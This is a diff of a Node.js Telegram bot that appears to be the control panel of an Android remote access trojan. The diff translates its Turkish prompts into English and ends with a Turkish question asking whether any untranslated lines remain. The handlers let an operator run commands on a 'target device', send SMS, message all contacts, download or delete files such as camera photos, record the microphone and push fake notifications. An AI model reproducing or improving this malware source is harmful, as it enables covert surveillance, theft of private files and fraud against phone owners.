-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -551,12 +551,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -570,12 +570,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -589,12 +589,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -608,12 +608,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -627,12 +627,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -640,16 +640,16 @@ appBot.on("callback_query", (callbackQuery) => {
     }
     if (commend == 'send_message') {
         appBot.deleteMessage(id, msg.message_id)
-        appBot.sendMessage(id, '°• 𝙇ü𝙩𝙛𝙚𝙣 𝙎𝙈𝙎 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙣𝙪𝙢𝙖𝙧𝙖𝙮ı 𝙮𝙖𝙣ı𝙩𝙡𝙖𝙮ı𝙣\n\n' +
-            '• ʏᴇʀᴇʟ ɴᴜᴍᴀʀᴀʟᴀʀᴀ ꜱᴍꜱ ɢöɴᴅᴇʀᴍᴇᴋ İꜱᴛİʏᴏʀꜱᴀɴıᴢ ʙᴀşıɴᴅᴀ ꜱıꜰıʀ ᴏʟᴀᴄᴀᴋ şᴇᴋİʟᴅᴇ ɢİʀᴇʙİʟİʀꜱİɴİᴢ, ᴀᴋꜱİ ᴛᴀᴋᴅİʀᴅᴇ üʟᴋᴇ ᴋᴏᴅᴜ ɪ̇ʟᴇ ʙİʀʟİᴋᴛᴇ ɢİʀİɴ',
+        appBot.sendMessage(id, '°• 𝙋𝙡𝙚𝙖𝙨𝙚 𝙧𝙚𝙥𝙡𝙮 𝙩𝙝𝙚 𝙣𝙪𝙢𝙗𝙚𝙧 𝙩𝙤 𝙬𝙝𝙞𝙘𝙝 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙝𝙚 𝙎𝙈𝙎\n\n' +
+            '•ɪꜰ ʏᴏᴜ ᴡᴀɴᴛ ᴛᴏ ꜱᴇɴᴅ ꜱᴍꜱ ᴛᴏ ʟᴏᴄᴀʟ ᴄᴏᴜɴᴛʀʏ ɴᴜᴍʙᴇʀꜱ, ʏᴏᴜ ᴄᴀɴ ᴇɴᴛᴇʀ ᴛʜᴇ ɴᴜᴍʙᴇʀ ᴡɪᴛʜ ᴢᴇʀᴏ ᴀᴛ ᴛʜᴇ ʙᴇɢɪɴɴɪɴɢ, ᴏᴛʜᴇʀᴡɪꜱᴇ ᴇɴᴛᴇʀ ᴛʜᴇ ɴᴜᴍʙᴇʀ ᴡɪᴛʜ ᴛʜᴇ ᴄᴏᴜɴᴛʀʏ ᴄᴏᴅᴇ',
             {reply_markup: {force_reply: true}})
         currentUuid = uuid
     }
     if (commend == 'send_message_to_all') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• 𝙏ü𝙢 𝙠𝙞ş𝙞𝙡𝙚𝙧𝙚 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-                '• ᴍᴇꜱᴀᴊᴅᴀᴋİ ᴋᴀʀᴀᴋᴛᴇʀ ꜱᴀʏıꜱı İᴢİɴ ᴠᴇʀİʟᴇɴ ꜱıɴıʀı ᴀşᴀʀꜱᴀ ᴍᴇꜱᴀᴊıɴ ɢöɴᴅᴇʀİʟᴍᴇʏᴇᴄᴇğİɴᴇ ᴅİᴋᴋᴀᴛ ᴇᴅİɴ',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙤 𝙖𝙡𝙡 𝙘𝙤𝙣𝙩𝙖𝙘𝙩𝙨\n\n' +
+            '• ʙᴇ ᴄᴀʀᴇꜰᴜʟ ᴛʜᴀᴛ ᴛʜᴇ ᴍᴇꜱꜱᴀɢᴇ ᴡɪʟʟ ɴᴏᴛ ʙᴇ ꜱᴇɴᴛ ɪꜰ ᴛʜᴇ ɴᴜᴍʙᴇʀ ᴏꜰ ᴄʜᴀʀᴀᴄᴛᴇʀꜱ ɪɴ ʏᴏᴜʀ ᴍᴇꜱꜱᴀɢᴇ ɪꜱ ᴍᴏʀᴇ ᴛʜᴀɴ ᴀʟʟᴏᴡᴇᴅ',
             {reply_markup: {force_reply: true}}
         )
         currentUuid = uuid
@@ -657,8 +657,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'file') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙣𝙙𝙞𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙙𝙤𝙨𝙮𝙖𝙣ı𝙣 𝙮𝙤𝙡𝙪𝙣𝙪 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• ᴛᴀᴍ ᴅᴏꜱʏᴀ ʏᴏʟᴜɴᴜ ɢİʀᴍᴇɴİᴢᴇ ɢᴇʀᴇᴋ ʏᴏᴋᴛᴜʀ, ᴀɴᴀ ᴅİᴢİɴİ ɢİʀᴍᴇɴİᴢ ʏᴇᴛᴇʀʟİᴅİʀ. Öʀɴᴇğİɴ ɢᴀʟᴇʀİ ᴅᴏꜱʏᴀʟᴀʀı İçİɴ <b> DCIM/Camera </b> ɢİʀᴇʙİʟİʀꜱİɴİᴢ.',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙥𝙖𝙩𝙝 𝙤𝙛 𝙩𝙝𝙚 𝙛𝙞𝙡𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙙𝙤𝙬𝙣𝙡𝙤𝙖𝙙\n\n' +
+            '• ʏᴏᴜ ᴅᴏ ɴᴏᴛ ɴᴇᴇᴅ ᴛᴏ ᴇɴᴛᴇʀ ᴛʜᴇ ꜰᴜʟʟ ꜰɪʟᴇ ᴘᴀᴛʜ, ᴊᴜꜱᴛ ᴇɴᴛᴇʀ ᴛʜᴇ ᴍᴀɪɴ ᴘᴀᴛʜ. ꜰᴏʀ ᴇxᴀᴍᴘʟᴇ, ᴇɴᴛᴇʀ<b> DCIM/Camera </b> ᴛᴏ ʀᴇᴄᴇɪᴠᴇ ɢᴀʟʟᴇʀʏ ꜰɪʟᴇꜱ.',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -666,8 +666,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'delete_file') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• 𝙎𝙞𝙡𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙙𝙤𝙨𝙮𝙖𝙣ı𝙣 𝙮𝙤𝙡𝙪𝙣𝙪 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• ᴛᴀᴍ ᴅᴏꜱʏᴀ ʏᴏʟᴜɴᴜ ɢİʀᴍᴇɴİᴢᴇ ɢᴇʀᴇᴋ ʏᴏᴋᴛᴜʀ, ᴀɴᴀ ᴅİᴢİɴİ ɢİʀᴍᴇɴİᴢ ʏᴇᴛᴇʀʟİᴅİʀ. Öʀɴᴇğİɴ ɢᴀʟᴇʀİ ᴅᴏꜱʏᴀʟᴀʀı İçİɴ <b> DCIM/Camera </b> ɢİʀᴇʙİʟİʀꜱİɴİᴢ.',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙥𝙖𝙩𝙝 𝙤𝙛 𝙩𝙝𝙚 𝙛𝙞𝙡𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙙𝙚𝙡𝙚𝙩𝙚\n\n' +
+            '• ʏᴏᴜ ᴅᴏ ɴᴏᴛ ɴᴇᴇᴅ ᴛᴏ ᴇɴᴛᴇʀ ᴛʜᴇ ꜰᴜʟʟ ꜰɪʟᴇ ᴘᴀᴛʜ, ᴊᴜꜱᴛ ᴇɴᴛᴇʀ ᴛʜᴇ ᴍᴀɪɴ ᴘᴀᴛʜ. ꜰᴏʀ ᴇxᴀᴍᴘʟᴇ, ᴇɴᴛᴇʀ<b> DCIM/Camera </b> ᴛᴏ ᴅᴇʟᴇᴛᴇ ɢᴀʟʟᴇʀʏ ꜰɪʟᴇꜱ.',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -675,8 +675,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'microphone') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• 𝙈𝙞𝙠𝙧𝙤𝙛𝙤𝙣𝙪𝙣 𝙣𝙚 𝙠𝙖𝙙𝙖𝙧 𝙨ü𝙧𝙚 𝙠𝙖𝙮ı𝙩 𝙖𝙡𝙢𝙖𝙨ı𝙣ı 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯𝙞 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• ꜱüʀᴇʏİ ꜱᴀɴİʏᴇ ᴄİɴꜱİɴᴅᴇɴ ꜱᴀʏıꜱᴀʟ ᴏʟᴀʀᴀᴋ ɢİʀᴍᴇʟİꜱİɴİᴢ',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙝𝙤𝙬 𝙡𝙤𝙣𝙜 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙝𝙚 𝙢𝙞𝙘𝙧𝙤𝙥𝙝𝙤𝙣𝙚 𝙩𝙤 𝙗𝙚 𝙧𝙚𝙘𝙤𝙧𝙙𝙚𝙙\n\n' +
+            '• ɴᴏᴛᴇ ᴛʜᴀᴛ ʏᴏᴜ ᴍᴜꜱᴛ ᴇɴᴛᴇʀ ᴛʜᴇ ᴛɪᴍᴇ ɴᴜᴍᴇʀɪᴄᴀʟʟʏ ɪɴ ᴜɴɪᴛꜱ ᴏꜰ ꜱᴇᴄᴏɴᴅꜱ',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -684,8 +684,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'toast') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• 𝙃𝙚𝙙𝙚𝙛 𝙘𝙞𝙝𝙖𝙯𝙙𝙖 𝙜ö𝙧ü𝙣𝙢𝙚𝙨𝙞𝙣𝙞 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• ᴛᴏᴀꜱᴛ, ᴄİʜᴀᴢ ᴇᴋʀᴀɴıɴᴅᴀ ʙİʀᴋᴀç ꜱᴀɴİʏᴇ ɢöʀüɴᴇɴ ᴋıꜱᴀ ʙİʀ ᴍᴇꜱᴀᴊᴅıʀ',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙩𝙝𝙖𝙩 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙖𝙥𝙥𝙚𝙖𝙧 𝙤𝙣 𝙩𝙝𝙚 𝙩𝙖𝙧𝙜𝙚𝙩 𝙙𝙚𝙫𝙞𝙘𝙚\n\n' +
+            '• ᴛᴏᴀꜱᴛ ɪꜱ ᴀ ꜱʜᴏʀᴛ ᴍᴇꜱꜱᴀɢᴇ ᴛʜᴀᴛ ᴀᴘᴘᴇᴀʀꜱ ᴏɴ ᴛʜᴇ ᴅᴇᴠɪᴄᴇ ꜱᴄʀᴇᴇɴ ꜰᴏʀ ᴀ ꜰᴇᴡ ꜱᴇᴄᴏɴᴅꜱ',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -693,8 +693,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'show_notification') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• 𝘽𝙞𝙡𝙙𝙞𝙧𝙞𝙢 𝙤𝙡𝙖𝙧𝙖𝙠 𝙜ö𝙧ü𝙣𝙢𝙚𝙨𝙞𝙣𝙞 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• ᴍᴇꜱᴀᴊıɴıᴢ ʜᴇᴅᴇꜰ ᴄİʜᴀᴢıɴ ᴅᴜʀᴜᴍ çᴜʙᴜğᴜɴᴅᴀ ɴᴏʀᴍᴀʟ ʙİʀ ʙİʟᴅİʀİᴍ ɢİʙİ ɢöʀüɴᴇᴄᴇᴋᴛİʀ',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙖𝙥𝙥𝙚𝙖𝙧 𝙖𝙨 𝙣𝙤𝙩𝙞𝙛𝙞𝙘𝙖𝙩𝙞𝙤𝙣\n\n' +
+            '• ʏᴏᴜʀ ᴍᴇꜱꜱᴀɢᴇ ᴡɪʟʟ ʙᴇ ᴀᴘᴘᴇᴀʀ ɪɴ ᴛᴀʀɢᴇᴛ ᴅᴇᴠɪᴄᴇ ꜱᴛᴀᴛᴜꜱ ʙᴀʀ ʟɪᴋᴇ ʀᴇɢᴜʟᴀʀ ɴᴏᴛɪꜰɪᴄᴀᴛɪᴏɴ',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -702,8 +702,8 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'play_audio') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• Ç𝙖𝙡𝙢𝙖𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙨𝙚𝙨 𝙗𝙖ğ𝙡𝙖𝙣𝙩ı𝙨ı𝙣ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-            '• İꜱᴛᴇᴅİğİɴİᴢ ꜱᴇꜱİɴ ᴅᴏğʀᴜᴅᴀɴ ʙᴀğʟᴀɴᴛıꜱıɴı ɢİʀᴍᴇʟİꜱİɴİᴢ, ᴀᴋꜱİ ᴛᴀᴋᴅİʀᴅᴇ ꜱᴇꜱ çᴀʟıɴᴍᴀᴢ',
+            '°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙖𝙪𝙙𝙞𝙤 𝙡𝙞𝙣𝙠 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙥𝙡𝙖𝙮\n\n' +
+            '• ɴᴏᴛᴇ ᴛʜᴀᴛ ʏᴏᴜ ᴍᴜꜱᴛ ᴇɴᴛᴇʀ ᴛʜᴇ ᴅɪʀᴇᴄᴛ ʟɪɴᴋ ᴏꜰ ᴛʜᴇ ᴅᴇꜱɪʀᴇᴅ ꜱᴏᴜɴᴅ, ᴏᴛʜᴇʀᴡɪꜱᴇ ᴛʜᴇ ꜱᴏᴜɴᴅ ᴡɪʟʟ ɴᴏᴛ ʙᴇ ᴘʟᴀʏᴇᴅ',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -719,6 +719,3 @@ setInterval(function () {
     }
 }, 5000)
 appServer.listen(process.env.PORT || 8999);
-```[cite: 2]
-
-Gözüne çarpan başka bir İngilizce satır veya eksik yer var mı?
